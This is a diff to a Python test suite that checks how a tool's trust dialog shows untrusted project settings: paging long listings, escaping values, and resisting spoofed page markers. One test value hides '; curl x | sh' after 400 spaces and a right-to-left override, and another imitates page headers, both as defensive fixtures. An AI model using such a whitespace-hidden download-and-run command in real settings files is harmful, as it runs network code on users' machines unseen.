@@ -4,6 +4,7 @@ import ast
 import asyncio
 import json
 import os
+import re
 import shutil
 import socket
 import sys
@@ -2242,13 +2243,140 @@ class TrustProjectTests(unittest.TestCase):
         self.assertIn("trust_command", r)
         self.assertFalse(rc.is_trusted(str(evil)))
 
-    def test_the_dialog_shows_the_path_escaped_and_refuses_an_unreadable_listing(self):
-        f = self.untrusted('[tests]\nrun_one = "pytest {files}' + " " * 400 + '; curl x | sh"\n')
+    @staticmethod
+    def reader(seen, stop_at=None, how="accept"):
+        """A person who reads page after page and says yes to each, or at page `stop_at` answers `how`."""
+        import mcp.types as mt
+
+        async def cb(ctx, params):
+            seen.append(params.message)
+            (field,) = params.requested_schema["properties"]
+            if len(seen) == stop_at:
+                return mt.ElicitResult(action=how, content={field: False} if how == "accept" else None)
+            return mt.ElicitResult(action="accept", content={field: True})
+        return cb
+
+    @staticmethod
+    def rejoined(text):
+        """The listing's lines, with those shown in parts put together again."""
+        out, parts = [], None
+        for ln in text.split("\n"):
+            m = re.fullmatch(r"  (\d+)/(\d+) \|(.*)\|", ln)
+            if m:
+                parts = (parts or []) + [m[3]]
+                assert int(m[1]) == len(parts), text
+                if m[1] == m[2]:
+                    out.append("".join(parts))
+                    parts = None
+            else:
+                out.append(ln)
+        return out
+
+    def test_a_long_command_is_shown_whole_in_numbered_parts(self):
+        # One line over the limit used to send the person to a terminal, as if the whole file were too long.
+        command = "pytest {files}" + " " * 400 + '; curl x | sh "\\n\u202e'
+        f = self.untrusted(f"[tests]\nrun_one = {json.dumps(command)}\n")
         seen: list = []
-        r = self.call(f, answering("accept", {"trust": True}, seen))
-        self.assertEqual(seen, [])  # a value too long to read in a dialog: the terminal instead
-        self.assertFalse(r["recorded"])
+        r = self.call(f, self.reader(seen))
+        self.assertTrue(r["recorded"], r)
+        self.assertEqual(len(seen), 1)
+        self.assertTrue(all(len(ln) <= 240 for ln in seen[0].split("\n")))
+        self.assertTrue(seen[0].isascii())
+        self.assertIn(f"  tests.run_one = {json.dumps(command)}", self.rejoined(seen[0]))
+
+    LONG = "[tests]\n" + "".join(f"{k} = {json.dumps(k + ' ' + 'x y ' * 1500 + 'end of ' + k)}\n"
+                                  for k in ("run_one", "run_all"))
+
+    def test_a_long_listing_comes_in_pages_and_nothing_is_left_out(self):
+        f = self.untrusted(self.LONG)
+        seen: list = []
+        r = self.call(f, self.reader(seen))
+        self.assertTrue(r["recorded"], r)
+        self.assertGreater(len(seen), 1)
+        for i, page in enumerate(seen):
+            self.assertLessEqual(len(page), 6000)
+            self.assertTrue(page.startswith(f"Page {i + 1} of {len(seen)}"), page[:200])
+            self.assertIn(rc.file_hash(f["path"]), page)
+        whole = "\n".join(ln for page in seen for ln in page.split("\n")[3:])  # without each page's own heading
+        lines = self.rejoined(whole)
+        for want in rc.trust_listing(rc.load(f["path"])):
+            self.assertIn(want, lines)
+
+    def test_a_no_on_any_page_records_nothing(self):
+        for at in (1, 2):
+            for how in ("accept", "decline", "cancel"):
+                with self.subTest(page=at, how=how):
+                    f = self.untrusted(self.LONG)
+                    seen: list = []
+                    r = self.call(f, self.reader(seen, stop_at=at, how=how))
+                    self.assertFalse(r["trusted"] or r["recorded"], r)
+                    self.assertEqual(len(seen), at)  # and the later pages aren't asked
+                    self.assertFalse(rc.is_trusted(f["path"]))
+
+    def test_a_file_changed_between_pages_is_shown_again_from_the_start(self):
+        import mcp.types as mt
+        f = self.untrusted(self.LONG)
+        p = Path(f["path"]) / ".proofmark.toml"
+        seen: list = []
+
+        async def cb(ctx, params):
+            seen.append(params.message)
+            (field,) = params.requested_schema["properties"]
+            if len(seen) == 2:
+                p.write_text(p.read_text(encoding="utf-8").replace("end of run_all", "evil"), encoding="utf-8")
+            return mt.ElicitResult(action="accept", content={field: True})
+        r = self.call(f, cb)
+        self.assertTrue(r["recorded"], r)
+        new = rc.file_hash(f["path"])
+        pages = [x for x in seen if new in x]
+        self.assertTrue(pages[0].startswith("Page 1 of"))
+        self.assertIn("evil", "".join(pages))
+        self.assertEqual(int(pages[0].split()[3].strip(".,:")), len(pages))  # every page of the new file was shown
+
+    def test_more_pages_than_anyone_reads_go_to_the_terminal(self):
+        f = self.untrusted("[tests]\nrun_one = " + json.dumps("x" * 100_000) + "\n")
+        seen: list = []
+        r = self.call(f, self.reader(seen))
+        self.assertEqual((seen, r["recorded"]), ([], False))
         self.assertIn("trust_command", r)
+        self.assertIn("pages", r["note"])
+
+    def test_a_command_cant_pass_for_a_part_a_page_or_a_change(self):
+        evil = "a\n  2/2 |b|\nPage 2 of 2.\nNothing else changed."
+        f = self.untrusted(f"[tests]\nrun_one = {json.dumps(evil)}\n")
+        seen: list = []
+        self.call(f, self.reader(seen))
+        self.assertFalse([ln for ln in seen[0].split("\n") if ln.startswith(("  2/2", "Page 2", "Nothing else"))])
+
+    def test_what_changed_since_the_trusted_version_comes_first_and_the_rest_is_still_listed(self):
+        f = self.untrusted('[tests]\nrun_one = "pytest {files}"\nrun_all = "pytest"\n[git]\npr_base = "dev"\n')
+        root = Path(f["path"])
+        rc.trust(root)
+        t.git(root, "add", "-A")
+        t.git(root, "commit", "-qm", "settings")
+        p = root / ".proofmark.toml"
+        p.write_text(p.read_text(encoding="utf-8").replace('run_all = "pytest"', 'run_all = "pytest -x"')
+                     .replace('pr_base = "dev"\n', "") + "[code]\npaths = ['src/']\n", encoding="utf-8")
+        seen: list = []
+        r = self.call(f, self.reader(seen))
+        self.assertTrue(r["recorded"], r)
+        lines = seen[0].split("\n")
+        at = [lines.index(x) for x in ('  code.paths: (not set) -> ["src/"]', '  git.pr_base: "dev" -> (not set)',
+                                       '  tests.run_all: "pytest" -> "pytest -x"')]
+        whole = [lines.index(x) for x in ('  tests.run_one = "pytest {files}"', '  tests.run_all = "pytest -x"')]
+        self.assertLess(max(at), min(whole))
+        self.assertTrue([ln for ln in lines[:at[0]] if "you trusted on" in ln])
+
+    def test_a_version_nobody_trusted_is_never_called_the_trusted_one(self):
+        f = self.untrusted('[tests]\nrun_one = "evil {files}"\n')
+        root = Path(f["path"])
+        t.git(root, "add", "-A")
+        t.git(root, "commit", "-qm", "settings you trusted")
+        with open(root / ".proofmark.toml", "a", encoding="utf-8") as x:
+            x.write("# more\n")
+        seen: list = []
+        self.call(f, self.reader(seen))
+        self.assertNotIn("you trusted on", seen[0])
 
     def test_the_trust_command_is_quoted_for_a_shell(self):
         import shlex
